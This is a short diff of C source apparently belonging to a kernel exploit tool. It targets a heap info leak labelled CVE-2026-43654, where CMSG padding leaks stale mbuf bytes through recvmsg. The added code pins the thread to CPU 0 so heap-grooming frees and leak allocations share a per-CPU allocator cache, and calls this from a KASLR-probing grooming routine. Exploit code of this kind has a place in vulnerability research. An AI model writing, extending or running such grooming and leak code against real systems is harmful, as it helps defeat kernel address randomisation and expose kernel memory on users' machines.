@@ -1208,6 +1208,16 @@ static void ave_raw_probes(void)
     printf("[i] ave-raw: probes done\n");
 }
 
+static void pin_cpu0(void)
+{
+    // Per-cpu zalloc magazines: keep groom frees and leak allocs on same CPU.
+    integer_t cpu = 0;
+    kern_return_t kr = thread_policy_set(mach_thread_self(),
+                                       THREAD_AFFINITY_POLICY,
+                                       (thread_policy_t)&cpu, 1);
+    printf("[i] 43654g: affinity cpu0 kr=%d\n", kr);
+}
+
 // ===== CVE-2026-43654: CMSG padding heap info leak =====
 // sbcreatecontrol never zeroes CMSG_SPACE-CMSG_LEN padding; stale mbuf heap
 // bytes leak into recvmsg control buffer. Local UDP loopback, unprivileged.
@@ -1376,6 +1386,7 @@ static void leak_round_g(int mode)
 
 static void groom_kaslr_probe(void)
 {
+    pin_cpu0();
     // nfds variants -> different SCM_RIGHTS mbuf sizes/zones
     int nfds_list[] = {4, 8, 16, 32};
     for (int g = 0; g < 4; g++) {
